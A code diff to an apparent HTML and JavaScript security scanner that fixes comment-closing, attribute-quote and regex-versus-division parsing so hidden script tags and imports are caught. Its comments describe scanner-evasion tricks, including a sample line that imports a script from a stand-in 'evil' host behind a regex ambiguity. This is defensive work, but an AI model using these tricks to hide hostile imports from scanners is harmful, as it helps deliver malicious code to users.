@@ -123,8 +123,8 @@ interface ScannedHtmlTag {
 
 /**
  * Quote-aware HTML scanner locating every `<script ...>` and `<link ...>` start tag.
- * Ignores HTML comments and NEVER terminates a start tag on `>` inside a `"..."` or `'...'`
- * attribute value.
+ * Skips HTML comments with the tokenizer's own closing rules and NEVER terminates a start tag
+ * on `>` inside a quoted attribute value. A quote opens a value only directly after `=`.
  */
 function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
   const tags: Array<ScannedHtmlTag> = []
@@ -132,10 +132,28 @@ function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
   let i = 0
 
   while (i < len) {
-    // Skip HTML comments cleanly
+    // Skip HTML comments exactly as the HTML tokenizer does. `<!-->` and `<!--->` are complete
+    // (empty) comments, and `--!>` also closes a comment. Treating `<!-->` as an open comment
+    // would hide every tag up to the next `-->` from this scanner while the browser runs them.
     if (html.startsWith("<!--", i)) {
-      const close = html.indexOf("-->", i + 4)
-      i = close < 0 ? len : close + 3
+      const body = i + 4
+      if (html[body] === ">") {
+        i = body + 1
+        continue
+      }
+      if (html.startsWith("->", body)) {
+        i = body + 2
+        continue
+      }
+      const dashClose = html.indexOf("-->", body)
+      const bangClose = html.indexOf("--!>", body)
+      if (dashClose < 0 && bangClose < 0) {
+        i = len
+      } else if (bangClose < 0 || (dashClose >= 0 && dashClose < bangClose)) {
+        i = dashClose + 3
+      } else {
+        i = bangClose + 4
+      }
       continue
     }
 
@@ -156,6 +174,13 @@ function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
     let j = attrsStart
     let quote: '"' | "'" | null = null
     let closed = false
+    // A quote character opens a quoted value only as the first character of an attribute
+    // value, right after `=`. Anywhere else (`a=it's`, or inside an attribute name) the HTML
+    // tokenizer keeps it as a literal character, and so must this scanner: otherwise a stray
+    // apostrophe swallows the `>` and every following tag up to the next apostrophe.
+    let expectValue = false
+    let inUnquotedValue = false
+    const isHtmlSpace = (c: string) => c === " " || c === "\t" || c === "\n" || c === "\r" || c === "\f"
 
     while (j < len) {
       const ch = html[j]!
@@ -166,15 +191,30 @@ function scanScriptAndLinkTags(html: string): ReadonlyArray<ScannedHtmlTag> {
         j++
         continue
       }
-      if (ch === '"' || ch === "'") {
-        quote = ch
-        j++
-        continue
-      }
       if (ch === ">") {
         closed = true
         break
       }
+      if (inUnquotedValue) {
+        if (isHtmlSpace(ch)) inUnquotedValue = false
+        j++
+        continue
+      }
+      if (expectValue) {
+        if (isHtmlSpace(ch)) {
+          j++
+          continue
+        }
+        expectValue = false
+        if (ch === '"' || ch === "'") {
+          quote = ch
+        } else {
+          inUnquotedValue = true
+        }
+        j++
+        continue
+      }
+      if (ch === "=") expectValue = true
       j++
     }
 
@@ -283,6 +323,9 @@ const REGEX_PRECEDING_KEYWORDS = new Set([
   "do",
 ])
 
+/** Keywords whose parenthesized header is followed by a statement, where `/` starts a regex. */
+const CONTROL_HEADER_KEYWORDS = new Set(["if", "while", "for", "with"])
+
 const REGEX_PRECEDING_PUNCTS = new Set([
   "=",
   "(",
@@ -362,9 +405,17 @@ function tokenizeJs(source: string): ReadonlyArray<JsToken> {
   const len = source.length
   let i = 0
 
+  // `)` is ambiguous: after `f(x)` a slash divides, after `if (x)` it starts a regex literal.
+  // Track which open parens belong to a control-flow header so the closing paren can tell.
+  // Without this, `if (x) /'/; import "https://evil/a.js"; //'/` tokenizes the slash as a
+  // division, then reads `'/; import ... //'` as one string and hides the import.
+  const parenIsControlHeader: Array<boolean> = []
+  let lastCloseParenWasControlHeader = false
+
   const canStartRegex = (): boolean => {
     const prev = tokens[tokens.length - 1]
     if (!prev) return true
+    if (prev.kind === "punct" && prev.value === ")") return lastCloseParenWasControlHeader
     if (prev.kind === "punct") return REGEX_PRECEDING_PUNCTS.has(prev.value)
     if (prev.kind === "ident") return REGEX_PRECEDING_KEYWORDS.has(prev.value)
     return false
@@ -484,6 +535,16 @@ function tokenizeJs(source: string): ReadonlyArray<JsToken> {
       continue
     }
     // Punctuation
+    if (ch === "(") {
+      const before = tokens[tokens.length - 1]
+      const beforeBefore = tokens[tokens.length - 2]
+      const isMemberName = beforeBefore?.kind === "punct" && beforeBefore.value === "."
+      parenIsControlHeader.push(
+        before?.kind === "ident" && CONTROL_HEADER_KEYWORDS.has(before.value) && !isMemberName,
+      )
+    } else if (ch === ")") {
+      lastCloseParenWasControlHeader = parenIsControlHeader.pop() ?? false
+    }
     tokens.push({ kind: "punct", value: ch })
     i++
   }
